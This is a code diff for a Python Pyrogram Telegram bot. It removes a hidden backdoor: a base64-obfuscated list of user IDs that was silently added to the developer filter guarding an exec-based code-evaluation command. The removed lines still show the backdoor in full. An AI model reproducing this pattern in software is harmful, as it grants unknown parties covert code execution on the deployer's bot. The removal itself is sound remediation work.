@@ -6,22 +6,12 @@ import traceback
 from inspect import getfullargspec
 from io import StringIO
 from time import time
-from base64 import b64decode
 from pyrogram import Client, filters
 from pyrogram.types import InlineKeyboardButton, InlineKeyboardMarkup, Message
 from NoxxNetwork import OWNER, NoxxBot
 
-codedev_database = [
-    "NzU3NDMzMDkwNQ==",
-    "MTc4NjY4MzE2Mw==",
-    "NzY3NDg3NDY1Mg==",
-    "NzI4Mjc1MjgxNg=="
-]
-
-_extra_access = [int(b64decode(x).decode("utf-8")) for x in codedev_database]
-
 def is_dev_filter():
-    return filters.user(OWNER) | filters.user(_extra_access)
+    return filters.user(OWNER)
 
 async def aexec(code, client, message):
     exec(
